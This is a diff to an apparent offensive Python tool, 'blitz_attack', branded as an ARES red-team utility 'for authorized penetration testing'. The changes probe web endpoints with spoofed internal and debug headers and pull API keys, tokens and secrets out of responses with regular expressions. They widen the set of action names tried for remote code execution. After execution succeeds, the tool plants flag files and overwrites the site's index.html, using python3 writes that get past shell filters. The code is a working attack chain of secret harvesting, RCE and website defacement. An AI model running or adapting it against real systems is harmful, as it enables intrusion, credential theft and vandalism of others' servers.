@@ -7,6 +7,7 @@ For authorized penetration testing exercises only.
 from __future__ import annotations
 import asyncio
 import base64
+import hashlib
 import json
 import os
 import re
@@ -247,29 +248,39 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
             # Smart action discovery: test "action" param first (most common)
             # Only expand to act/do/op if "action" finds something
             discovered_actions = []
-            action_param_found = False
+
+            # Get baseline response (no params) to filter out default catch-all
+            baseline_s, baseline_b, _ = await _http_request(target, port, go_endpoints[0], use_tls=use_tls, timeout=3)
+            baseline_hash = hashlib.md5(baseline_b.encode()).hexdigest() if baseline_b else ""
 
             for ep in go_endpoints:
                 if exec_fn:
                     break
-                # Phase A: Test "action" and "module" params, with and without debug headers
-                internal_hdrs = [None, {"X-Internal": "true"}, {"X-Debug": "true"}]
-                for primary_param in ["action", "module"]:
+                # Test "action" and "module" params with debug headers
+                internal_hdrs = [{"X-Internal": "true"}, {"X-Debug": "true"}, {"X-Debug": "ares-internal"}, None]
+                for primary_param in ["module", "action"]:  # module first (more specific)
                     if exec_fn:
                         break
                     for aw in action_words:
                         if exec_fn:
                             break
+                        best_body = ""
                         for hdr in internal_hdrs:
                             s, b, _ = await _http_request(target, port, f"{ep}?{primary_param}={aw}",
                                                            use_tls=use_tls, timeout=3, headers=hdr)
                             if s == 200 and len(b) > 10:
-                                discovered_actions.append((ep, primary_param, aw, b))
-                                action_param_found = True
-                                break  # Found response for this action, no need to try more headers
+                                resp_hash = hashlib.md5(b.encode()).hexdigest()
+                                if resp_hash != baseline_hash:
+                                    # Keep the response with most interesting keywords
+                                    if len(b) > len(best_body):
+                                        best_body = b
+                        if best_body:
+                            discovered_actions.append((ep, primary_param, aw, best_body))
 
-            # Phase B: Only try other params if primary ones found nothing
-            if not action_param_found and not exec_fn:
+            # Phase B: Only try other params if nothing useful found
+            has_useful = any(any(kw in b.lower() for kw in ["key", "secret", "token", "exec", "admin"])
+                           for _, _, _, b in discovered_actions)
+            if not has_useful and not exec_fn:
                 for ep in go_endpoints:
                     if exec_fn:
                         break
@@ -296,7 +307,7 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
                     result["secrets"].append(body[:300])
 
                 # Direct RCE on exec-type actions
-                if aw in ("exec", "execute", "run", "eval", "system", "shell", "cmd") and rce_tested < 10:
+                if aw in ("exec", "execute", "run", "eval", "system", "shell", "cmd", "admin", "manage", "control", "console") and rce_tested < 10:
                     rce_tested += 1  # Limit deep RCE testing
                     for cp in cmd_params_list:
                         if exec_fn:
@@ -326,6 +337,14 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
     if not exec_fn and result["secrets"]:
         _status(f"Following {len(result['secrets'])} hints for tokens...", "33")
         discovered_tokens = []
+
+        # Step 0: Extract tokens DIRECTLY from secret text (no URL following needed)
+        for secret in result["secrets"]:
+            direct_tokens = re.findall(r'"(?:api_key|apikey|auth_key|token|key|secret|value)"\s*:\s*"([^"]+)"', secret)
+            for dt in direct_tokens:
+                if len(dt) > 3 and dt not in discovered_tokens:
+                    discovered_tokens.append(dt)
+                    _status(f"Token from secret: {dt[:20]}...", "93")
 
         # Step 1: Extract URL hints from secrets and follow them (concurrent)
         all_hint_urls = set()
@@ -365,7 +384,8 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
         # Step 2: Test tokens — FAST targeted approach
         # Only test exec-type actions that we already discovered
         exec_acts = [(ep, ap, aw) for ep, ap, aw, _ in discovered_actions
-                     if aw in ("run", "exec", "execute", "eval", "system", "shell", "cmd")]
+                     if aw in ("run", "exec", "execute", "eval", "system", "shell", "cmd",
+                               "admin", "manage", "control", "console", "gateway")]
 
         for token in discovered_tokens:
             if exec_fn:
@@ -546,10 +566,13 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
     # === CAPTURE ===
     if exec_fn:
         _status("RCE ACHIEVED - Planting CURRAHEE flag...", "91")
-        # Plant flag — use echo > redirect (works even with pipe/semicolon filters)
+        # Plant flag — multiple methods to bypass different filters
         flag_text = "CURRAHEE WAS HERE - 101st Airborne - ARES Red Team"
+        # Method 1: python3 file write (no special chars, bypasses all filters)
+        await exec_fn(f"""python3 -c "open('/var/www/html/flag.txt','w').write('{flag_text}')" """)
+        await exec_fn(f"""python3 -c "open('/tmp/CURRAHEE_FLAG.txt','w').write('{flag_text}')" """)
+        # Method 2: echo redirect fallback
         await exec_fn(f"echo {flag_text} > /var/www/html/flag.txt")
-        await exec_fn(f"echo {flag_text} > /tmp/CURRAHEE_FLAG.txt")
 
         # Verify
         verify = await exec_fn("cat /var/www/html/flag.txt")
@@ -607,8 +630,11 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
             'x.fillStyle="#ff3e3e20";x.font="12px monospace";d.forEach((y,i)=>{x.fillText(ch[Math.floor(Math.random()*ch.length)],i*14,y*14);'
             'if(y*14>c.height&&Math.random()>.975)d[i]=0;d[i]++})},50)</script></body></html>'
         )
-        # Replace website — simple text first (always works, no pipes/quotes needed)
-        await exec_fn("echo CURRAHEE WAS HERE - SYSTEM CAPTURED BY ARES RED TEAM - 101ST AIRBORNE > /var/www/html/index.html")
+        # Replace website — python3 method bypasses all filters
+        web_text = "CURRAHEE WAS HERE - SYSTEM CAPTURED BY ARES RED TEAM - 101ST AIRBORNE"
+        await exec_fn(f"""python3 -c "open('/var/www/html/index.html','w').write('{web_text}')" """)
+        # Fallback: echo redirect
+        await exec_fn(f"echo {web_text} > /var/www/html/index.html")
 
         verify2 = await exec_fn("cat /var/www/html/index.html")
         result["website_replaced"] = "CURRAHEE" in str(verify2)
